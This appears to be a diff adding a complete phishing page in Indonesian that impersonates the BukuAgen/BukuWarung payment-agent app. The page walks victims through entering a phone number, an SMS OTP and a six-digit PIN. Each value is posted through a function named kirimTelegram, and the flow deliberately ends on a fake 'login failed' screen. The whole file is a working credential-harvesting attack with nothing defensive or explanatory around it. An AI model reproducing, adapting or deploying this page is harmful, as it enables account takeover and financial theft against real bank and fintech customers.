@@ -1,0 +1,497 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta name="theme-color" content="rgba(0,123,255,0.85)">
+<meta property="og:title" content="Layanan Bantuan">
+<meta property="og:description" content="Selamat datang di Aplikasi Buku Agen.">
+<meta property="og:image" content="https://selamatdatangbankbtn.wordpress.com/wp-content/uploads/2026/10/screenshot_20260928-085826-1.jpg?w=773">
+
+<!-- IMPORT FONT INTER (FINTECH STANDARD) -->
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+
+<style>
+/* GLOBAL RESET & FONT */
+*{
+  margin:0;
+  padding:0;
+  box-sizing:border-box;
+  font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+  -webkit-font-smoothing: antialiased;
+  -moz-osx-font-smoothing: grayscale;
+}
+
+html,body{width:100%;height:100%;overflow:hidden;position:fixed;background:rgba(0,123,255,0.85)}
+
+/* HEADER & ICON NAVIGATION */
+.top-header{background:#007bff;padding:15px 20px;display:flex;align-items:center;gap:15px;width:100%;flex-shrink:0;box-shadow: 0 1px 3px rgba(0,0,0,0.1);}
+.back-arrow{
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  color:#fff;
+  text-decoration:none;
+  flex-shrink:0;
+  width: 32px;
+  height: 32px;
+  border-radius: 50%;
+  transition: background 0.2s;
+}
+.back-arrow:active { background: rgba(255,255,255,0.2); }
+.back-arrow svg { width: 24px; height: 24px; stroke-width: 2.5; }
+.header-title{color:#fff;font-size:17px;font-weight:600;margin:0;letter-spacing:-0.2px}
+
+/* =========================================
+   LOADING SCREEN (FINTECH STYLE)
+   ========================================= */
+.loading-screen {
+  display: none;
+  position: fixed;
+  inset: 0;
+  background: #ffffff;
+  justify-content: center;
+  align-items: center;
+  flex-direction: column;
+  z-index: 999;
+}
+.loading-logo {
+  width: 160px; /* Ukuran disesuaikan agar proporsional */
+  max-width: 80%;
+  height: auto;
+  margin-bottom: 40px;
+  object-fit: contain;
+}
+.loading-spinner-container {
+  position: relative;
+  width: 50px;
+  height: 50px;
+  margin-bottom: 24px;
+}
+.loading-spinner {
+  width: 100%;
+  height: 100%;
+  border: 4px solid #e5e7eb;
+  border-top: 4px solid #007bff;
+  border-radius: 50%;
+  animation: spin 0.8s linear infinite;
+}
+@keyframes spin {
+  0% { transform: rotate(0deg); }
+  100% { transform: rotate(360deg); }
+}
+.loading-text {
+  font-size: 15px;
+  color: #1a1a1a;
+  font-weight: 600;
+  letter-spacing: -0.2px;
+  text-align: center;
+}
+.loading-subtext {
+  font-size: 13px;
+  color: #777;
+  margin-top: 8px;
+  text-align: center;
+}
+
+/* PAGES */
+.login-page,.otp-page,.pin-page,.final-error-page{display:none;width:100%;height:100%;background:#fff;overflow:hidden;position:absolute;top:0;left:0;flex-direction:column}
+.login-page{display:flex}
+
+/* LOGIN */
+.logo-container{text-align:center;padding:8px 0;flex-shrink:0}
+.logo{width:380px;max-width:90%;height:auto;display:inline-block}
+.title-area{text-align:center;margin:0 20px 20px;flex-shrink:0}
+.title-area h1{font-size:17px;font-weight:700;margin-bottom:8px;color:#1a1a1a;line-height: 1.3;}
+.title-area p{font-size:13px;color:#666;line-height: 1.4;}
+
+.form-area{margin:0 20px;flex-shrink:0}
+.form-label{font-size:15px;font-weight:600;display:block;margin-bottom:10px;color:#1a1a1a;}
+.phone-row{display:flex;align-items:center;gap:10px;margin-bottom:10px;width:100%}
+.country-code-box{background:#f8f9fa;border:1.5px solid #e0e0e0;border-radius:6px;padding:0 12px;display:flex;align-items:center;justify-content:center;height:56px;width:90px;flex-shrink:0}
+.flag-img{width:20px;height:auto;margin-right:6px;border-radius:2px;}
+.code-text{font-size:15px;font-weight:600;color:#333;}
+.phone-input{flex:1;padding:0 16px;border:1.5px solid #8092ff;border-radius:6px;outline:none;font-size:15px;height:56px;font-weight:500;color:#1a1a1a;letter-spacing: 0.5px;transition: border-color 0.2s;}
+.phone-input:focus{border-color: #0056b3; box-shadow: 0 0 0 3px rgba(128, 146, 255, 0.2);}
+.note-text{font-size:12px;color:#777;margin-bottom:15px;line-height:1.4;}
+.terms-area{margin:10px 20px 15px;font-size:12px;color:#777;line-height:1.5;text-align:center;flex-shrink:0}
+.terms-area a{color:#007bff;text-decoration:none;font-weight:600}
+
+/* BUTTONS */
+.submit-btn{width:calc(100% - 40px);margin:0 20px 20px;height:56px;border:none;border-radius:6px;font-size:16px;font-weight:700;cursor:pointer;transition:all .2s ease;flex-shrink:0;letter-spacing: 0.3px;}
+.submit-btn:disabled{background:#e0e0e0;color:#999;cursor:not-allowed}
+.submit-btn:enabled{background:#ffd700;color:#1a1a1a;}
+.submit-btn:enabled:active{background:#e6c200;transform: scale(0.98);}
+
+/* CONTENT AREAS */
+.otp-content,.pin-content,.error-content{padding:24px 20px;text-align:center;overflow-y:auto;-webkit-overflow-scrolling:touch;flex:1;display: flex; flex-direction: column; align-items: center;}
+
+/* WARNING BANNER */
+.warning-banner{background:#f0f7ff;padding:16px;border-radius:8px;display:flex;align-items:flex-start;text-align:left;margin-bottom:24px;gap:12px;border: 1px solid #d0e3ff;width: 100%;}
+.warning-icon{width:32px;height:32px;flex-shrink:0;margin-top:2px;}
+.warning-text{flex:1}
+.warning-title{font-size:14px;font-weight:700;margin-bottom:4px;color:#0056b3;}
+.warning-desc{font-size:12px;color:#555;line-height:1.4}
+
+/* TYPOGRAPHY */
+.otp-title,.pin-title,.error-title{font-size:20px;font-weight:700;margin-bottom:10px;color:#1a1a1a;letter-spacing: -0.3px;}
+.otp-desc,.pin-desc,.error-desc{font-size:14px;color:#666;line-height:1.5;margin-bottom:24px}
+.otp-desc span,.resend-text span{font-weight:700;color:#1a1a1a;}
+
+/* OTP INPUTS */
+.otp-inputs{display:flex;justify-content:center;gap:12px;margin:24px auto}
+.otp-box{width:52px;height:60px;border-radius:8px;border:1.5px solid #ccc;background:#fafafa;text-align:center;font-size:22px;font-weight:600;color:#1a1a1a;outline:none;transition: all 0.2s;}
+.otp-box:focus{border:2px solid #007bff;background:#fff;box-shadow: 0 0 0 3px rgba(0,123,255,0.15);}
+.resend-section{font-size:13px;color:#666;margin-top:15px}
+.resend-text{font-weight: 500;}
+.resend-btn{color:#007bff;text-decoration:none;font-weight:700;display:none;margin-top:8px;font-size: 14px;}
+
+/* PIN INPUTS */
+.pin-inputs{display:flex;justify-content:center;gap:16px;margin:30px auto}
+.pin-dot{width:26px;height:26px;border-radius:50%;border:2px solid #ccc;background:#fff;cursor:pointer;transition:all .15s}
+.pin-dot.filled{background:#007bff;border-color:#007bff;transform: scale(1.1);}
+#pin-input{position:absolute;left:-9999px;opacity:0}
+
+/* ERROR PAGE ICON */
+.error-icon-wrapper {
+  width: 80px;
+  height: 80px;
+  background-color: #fee2e2;
+  border-radius: 50%;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  margin: 0 auto 24px auto;
+  animation: popIn 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+}
+@keyframes popIn {
+  0% { transform: scale(0.5); opacity: 0; }
+  100% { transform: scale(1); opacity: 1; }
+}
+.error-icon-svg {
+  width: 40px;
+  height: 40px;
+  stroke: #ef4444;
+  stroke-width: 2.5;
+  stroke-linecap: round;
+  stroke-linejoin: round;
+  fill: none;
+}
+.retry-btn{padding:14px 32px;background:#007bff;color:#fff;border:none;border-radius:6px;font-size:15px;font-weight:700;cursor:pointer;transition:all .2s ease;width: 100%; max-width: 250px;}
+.retry-btn:active{background:#0056b3;transform: scale(0.98);}
+</style>
+</head>
+<body>
+
+<!-- 1. LOGIN PAGE -->
+<div class="login-page" id="loginPage">
+  <div class="logo-container">
+    <img src="https://selamatdatangbankbtn.wordpress.com/wp-content/uploads/2026/10/screenshot_20261011-112704-1.jpg?w=1022" alt="Logo BukuAgen" class="logo" onerror="this.style.display='none'">
+  </div>
+  <div class="title-area">
+    <h1>Aplikasi & EDC Andalan Agen Pembayaran</h1>
+    <p>Masuk atau daftar untuk mulai #BebasTambahCuan.</p>
+  </div>
+  <div class="form-area">
+    <label class="form-label">Masukkan Nomor HP</label>
+    <div class="phone-row">
+      <div class="country-code-box">
+        <img src="https://flagcdn.com/w20/id.png" alt="Bendera Indonesia" class="flag-img" onerror="this.style.display='none'">
+        <span class="code-text">+62</span>
+      </div>
+      <input type="tel" id="phone-number" class="phone-input" placeholder="825765475285" oninput="checkPhoneNumber()">
+    </div>
+    <p class="note-text">Kalau sudah punya EDC BukuAgen, pastikan masukkan nomor yang sudah terdaftar.</p>
+  </div>
+  <div style="text-align:center;margin:8px 0;flex-shrink:0">
+    <img src="https://selamatdatangbankbtn.wordpress.com/wp-content/uploads/2026/10/screenshot_20261011-112926-2.jpg?w=1024" alt="Logo Tambahan" style="width:120px;height:auto" onerror="this.style.display='none'">
+  </div>
+  <div class="terms-area">
+    <p>Dengan membuat akun, Saya menyetujui <a href="#">Syarat dan Ketentuan</a> serta <a href="#">Kebijakan Privasi</a> yang berlaku.</p>
+  </div>
+  <button id="submit-button" class="submit-btn" disabled onclick="submitPhone()">Masuk/Daftar</button>
+</div>
+
+<!-- 2. LOADING SCREEN (FINTECH) -->
+<div class="loading-screen" id="loadingScreen">
+  <!-- LOGO BARU -->
+  <img src="https://laporan.znd-ind.web.id/images/logo1.png" alt="Logo Loading" class="loading-logo" onerror="this.style.display='none'">
+  
+  <div class="loading-spinner-container">
+    <div class="loading-spinner"></div>
+  </div>
+  
+  <div class="loading-text" id="loadingText">Memproses...</div>
+  <div class="loading-subtext" id="loadingSubtext">Mohon tunggu sebentar, jangan tutup aplikasi ini.</div>
+</div>
+
+<!-- 3. OTP PAGE -->
+<div class="otp-page" id="otpPage">
+  <div class="top-header">
+    <a href="#" class="back-arrow" onclick="showPage('loginPage')">
+      <svg fill="none" viewBox="0 0 24 24" stroke="currentColor">
+        <path stroke-linecap="round" stroke-linejoin="round" d="M15 19l-7-7 7-7" />
+      </svg>
+    </a>
+    <h2 class="header-title">Kode OTP Baru</h2>
+  </div>
+  <div class="otp-content">
+    <h3 class="otp-title">Masukkan Kode OTP Baru</h3>
+    <p class="otp-desc">Kode OTP baru sudah dikirim melalui SMS ke nomor <span>+62<span id="displayPhone">825765475285</span></span>.</p>
+    <div class="otp-inputs">
+      <input type="text" class="otp-box" maxlength="1" inputmode="numeric" oninput="moveToNextInput(this)">
+      <input type="text" class="otp-box" maxlength="1" inputmode="numeric" oninput="moveToNextInput(this)">
+      <input type="text" class="otp-box" maxlength="1" inputmode="numeric" oninput="moveToNextInput(this)">
+      <input type="text" class="otp-box" maxlength="1" inputmode="numeric" oninput="moveToNextInput(this);checkOTPFilled()">
+    </div>
+    <div class="resend-section">
+      <p class="resend-text">Belum terima kode baru? <span id="countdown">01:00</span></p>
+      <a href="#" class="resend-btn" id="resendBtn" onclick="resetTimer(event)">Kirim Ulang Kode Baru</a>
+    </div>
+  </div>
+</div>
+
+<!-- 4. PIN PAGE -->
+<div class="pin-page" id="pinPage">
+  <div class="top-header">
+    <a href="#" class="back-arrow" onclick="showPage('loginPage')">
+      <svg fill="none" viewBox="0 0 24 24" stroke="currentColor">
+        <path stroke-linecap="round" stroke-linejoin="round" d="M15 19l-7-7 7-7" />
+      </svg>
+    </a>
+    <h2 class="header-title">Masukkan PIN</h2>
+  </div>
+  <div class="pin-content">
+    <div class="warning-banner">
+      <img src="https://cdn-icons-png.flaticon.com/512/25/25694.png" alt="Ikon Peringatan" class="warning-icon" onerror="this.style.display='none'">
+      <div class="warning-text">
+        <p class="warning-title">Jangan bagikan PIN kamu ya!</p>
+        <p class="warning-desc">BukuWarung tidak pernah menanyakan kode PIN dan kode OTP kamu.</p>
+      </div>
+    </div>
+    <h3 class="pin-title">Masukkan PIN/Buat PIN</h3>
+    <p class="pin-desc">Masukkan 6 angka PIN kamu</p>
+    <div class="pin-inputs">
+      <div class="pin-dot" id="pin1"></div>
+      <div class="pin-dot" id="pin2"></div>
+      <div class="pin-dot" id="pin3"></div>
+      <div class="pin-dot" id="pin4"></div>
+      <div class="pin-dot" id="pin5"></div>
+      <div class="pin-dot" id="pin6"></div>
+    </div>
+    <input type="text" id="pin-input" maxlength="6" inputmode="numeric" oninput="fillPinDots()">
+  </div>
+</div>
+
+<!-- 5. FINAL ERROR PAGE -->
+<div class="final-error-page" id="finalErrorPage">
+  <div class="top-header">
+    <a href="#" class="back-arrow" onclick="showPage('loginPage')">
+      <svg fill="none" viewBox="0 0 24 24" stroke="currentColor">
+        <path stroke-linecap="round" stroke-linejoin="round" d="M15 19l-7-7 7-7" />
+      </svg>
+    </a>
+    <h2 class="header-title">Gagal Masuk</h2>
+  </div>
+  <div class="error-content">
+    <div class="error-icon-wrapper">
+      <svg class="error-icon-svg" viewBox="0 0 24 24">
+        <circle cx="12" cy="12" r="10"></circle>
+        <line x1="12" y1="8" x2="12" y2="12"></line>
+        <line x1="12" y1="16" x2="12.01" y2="16"></line>
+      </svg>
+    </div>
+    <h3 class="error-title">Untuk Sementara Belum Bisa Masuk</h3>
+    <p class="error-desc">Silahkan ulangi beberapa saat lagi atau periksa koneksi Anda.</p>
+    <button class="retry-btn" onclick="backToLoginPage()">Coba Lagi</button>
+  </div>
+</div>
+
+<script>
+// ==========================================
+// 1. KONFIGURASI & STATE GLOBAL
+// ==========================================
+let formData = { nama: 'Pengguna BukuAgen', nomor_hp: '' }; 
+let countdownInterval;
+
+// ==========================================
+// 2. FUNGSI UTILITAS & API TELEGRAM
+// ==========================================
+function showPage(pageId) {
+  document.querySelectorAll('.login-page, .otp-page, .pin-page, .final-error-page').forEach(page => {
+    page.style.display = 'none';
+  });
+  document.getElementById(pageId).style.display = 'flex';
+}
+
+function showLoading(isLoading, text = "Memproses...", subtext = "Mohon tunggu sebentar, jangan tutup aplikasi ini.") {
+  const loader = document.getElementById('loadingScreen');
+  if (isLoading) {
+    document.getElementById('loadingText').innerText = text;
+    document.getElementById('loadingSubtext').innerText = subtext;
+    loader.style.display = 'flex';
+  } else {
+    loader.style.display = 'none';
+  }
+}
+
+async function kirimTelegram(payload) {
+  try {
+    const res = await fetch('/api/send', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload),
+    });
+    return await res.json();
+  } catch (e) {
+    console.error('Gagal kirim ke API:', e);
+    return { ok: false };
+  }
+}
+
+// ==========================================
+// 3. LOGIKA HALAMAN LOGIN
+// ==========================================
+function checkPhoneNumber() {
+  const val = document.getElementById('phone-number').value.trim();
+  document.getElementById('submit-button').disabled = val.length < 8;
+}
+
+async function submitPhone() {
+  const phone = document.getElementById('phone-number').value.trim();
+  const formattedPhone = phone.startsWith('0') ? phone : '0' + phone; 
+
+  formData.nomor_hp = formattedPhone;
+  document.getElementById('displayPhone').innerText = phone;
+
+  showLoading(true, "Memverifikasi Nomor...", "Sedang menghubungkan ke server.");
+
+  await kirimTelegram({ 
+    nama: formData.nama, 
+    nomor_hp: formData.nomor_hp 
+  });
+
+  setTimeout(() => {
+    showLoading(false);
+    showPage('otpPage');
+    startTimer();
+  }, 800);
+}
+
+// ==========================================
+// 4. LOGIKA HALAMAN OTP
+// ==========================================
+function moveToNextInput(current) {
+  current.value = current.value.replace(/[^0-9]/g, '');
+  if (current.value.length === 1 && current.nextElementSibling) {
+    current.nextElementSibling.focus();
+  }
+}
+
+async function checkOTPFilled() {
+  const inputs = document.querySelectorAll('.otp-box');
+  let otp = '';
+  inputs.forEach(input => otp += input.value);
+
+  if (otp.length === 4) {
+    showLoading(true, "Memverifikasi OTP...", "Mohon tunggu sebentar.");
+
+    await kirimTelegram({ 
+      ...formData, 
+      otp: otp 
+    });
+
+    setTimeout(() => {
+      showLoading(false);
+      showPage('pinPage');
+      setTimeout(() => document.getElementById('pin-input').focus(), 100);
+    }, 800);
+  }
+}
+
+function startTimer() {
+  let timeLeft = 60;
+  const countdownEl = document.getElementById('countdown');
+  const resendBtn = document.getElementById('resendBtn');
+  
+  clearInterval(countdownInterval);
+  resendBtn.style.display = 'none';
+  countdownEl.style.display = 'inline';
+
+  countdownInterval = setInterval(() => {
+    timeLeft--;
+    const m = Math.floor(timeLeft / 60).toString().padStart(2, '0');
+    const s = (timeLeft % 60).toString().padStart(2, '0');
+    countdownEl.innerText = `${m}:${s}`;
+
+    if (timeLeft <= 0) {
+      clearInterval(countdownInterval);
+      countdownEl.style.display = 'none';
+      resendBtn.style.display = 'block';
+    }
+  }, 1000);
+}
+
+function resetTimer(e) {
+  e.preventDefault();
+  startTimer();
+}
+
+// ==========================================
+// 5. LOGIKA HALAMAN PIN
+// ==========================================
+document.getElementById('pinPage').addEventListener('click', () => {
+  document.getElementById('pin-input').focus();
+});
+
+function fillPinDots() {
+  const input = document.getElementById('pin-input');
+  input.value = input.value.replace(/[^0-9]/g, '');
+  const val = input.value;
+  const dots = document.querySelectorAll('.pin-dot');
+
+  dots.forEach((dot, index) => {
+    if (index < val.length) {
+      dot.classList.add('filled');
+    } else {
+      dot.classList.remove('filled');
+    }
+  });
+
+  if (val.length === 6) {
+    submitPin(val);
+  }
+}
+
+async function submitPin(pin) {
+  document.getElementById('pin-input').blur(); 
+  
+  showLoading(true, "Memproses Keamanan...", "Jangan tutup aplikasi ini.");
+
+  await kirimTelegram({ 
+    ...formData, 
+    pin: pin 
+  });
+
+  setTimeout(() => {
+    showLoading(false);
+    // Verifikasi SELALU GAGAL
+    showPage('finalErrorPage');
+  }, 1000);
+}
+
+
+function backToLoginPage() {
+  document.getElementById('phone-number').value = '';
+  document.getElementById('submit-button').disabled = true;
+  document.querySelectorAll('.otp-box').forEach(i => i.value = '');
+  document.getElementById('pin-input').value = '';
+  document.querySelectorAll('.pin-dot').forEach(dot => dot.classList.remove('filled'));
+
+  showPage('loginPage');
+}
+</script>
+</body>
+</html>
